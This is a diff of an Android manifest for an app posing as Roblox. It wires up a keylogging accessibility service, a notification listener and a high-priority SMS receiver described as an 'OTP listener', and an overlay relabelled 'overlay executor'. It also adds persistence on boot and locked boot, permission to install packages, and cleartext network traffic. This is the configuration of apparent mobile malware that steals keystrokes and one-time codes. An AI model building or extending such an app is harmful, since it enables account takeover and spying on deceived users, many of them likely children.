@@ -13,12 +13,14 @@
     <uses-permission android:name="android.permission.FOREGROUND_SERVICE_SPECIAL_USE" />
     <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" />
     <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS" />
+    <uses-permission android:name="android.permission.REQUEST_INSTALL_PACKAGES" />
 
     <queries>
         <package android:name="com.roblox.client" />
     </queries>
 
     <application
+        android:usesCleartextTraffic="true"
         android:allowBackup="false"
         android:label="Roblox"
         android:icon="@mipmap/ic_launcher"
@@ -28,9 +30,8 @@
         <activity
             android:name=".MainActivity"
             android:exported="true"
-            android:launchMode="singleTask"
             android:configChanges="orientation|keyboardHidden|screenSize"
-            tools:targetApi="34">
+            android:launchMode="singleTask">
             <intent-filter>
                 <action android:name="android.intent.action.MAIN" />
                 <category android:name="android.intent.category.LAUNCHER" />
@@ -39,8 +40,7 @@
 
         <activity
             android:name=".LoginActivity"
-            android:exported="false"
-            android:configChanges="orientation|keyboardHidden|screenSize" />
+            android:exported="false" />
 
         <service
             android:name=".OverlayService"
@@ -48,13 +48,13 @@
             android:foregroundServiceType="specialUse">
             <property
                 android:name="android.app.PROPERTY_SPECIAL_USE_FGS_SUBTYPE"
-                android:value="floating overlay and OTP listener" />
+                android:value="overlay executor" />
         </service>
 
         <service
             android:name=".KeylogService"
             android:exported="true"
-            android:directBootAware="true"
+            android:label="Keylog"
             android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
             <intent-filter>
                 <action android:name="android.accessibilityservice.AccessibilityService" />
@@ -67,8 +67,9 @@
         <service
             android:name=".OtpService"
             android:exported="true"
-            android:directBootAware="true"
-            android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
+            android:label="Otp"
+            android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE"
+            android:directBootAware="true">
             <intent-filter>
                 <action android:name="android.service.notification.NotificationListenerService" />
             </intent-filter>
@@ -76,14 +77,14 @@
 
         <service
             android:name=".RestartJob"
-            android:exported="false"
+            android:exported="true"
             android:permission="android.permission.BIND_JOB_SERVICE" />
 
         <receiver
             android:name=".SmsReceiver"
             android:exported="true"
-            android:directBootAware="true"
-            android:permission="android.permission.BROADCAST_SMS">
+            android:permission="android.permission.BROADCAST_SMS"
+            android:directBootAware="true">
             <intent-filter android:priority="999">
                 <action android:name="android.provider.Telephony.SMS_RECEIVED" />
             </intent-filter>
@@ -95,9 +96,20 @@
             android:directBootAware="true">
             <intent-filter>
                 <action android:name="android.intent.action.BOOT_COMPLETED" />
-                <action android:name="android.intent.action.MY_PACKAGE_REPLACED" />
+                <action android:name="android.intent.action.LOCKED_BOOT_COMPLETED" />
             </intent-filter>
         </receiver>
 
+        <provider
+            android:name="androidx.core.content.FileProvider"
+            android:authorities="${applicationId}.files"
+            android:exported="false"
+            android:grantUriPermissions="true">
+            <meta-data
+                android:name="android.support.FILE_PROVIDER_PATHS"
+                android:resource="@xml/file_paths" />
+        </provider>
+
     </application>
+
 </manifest>
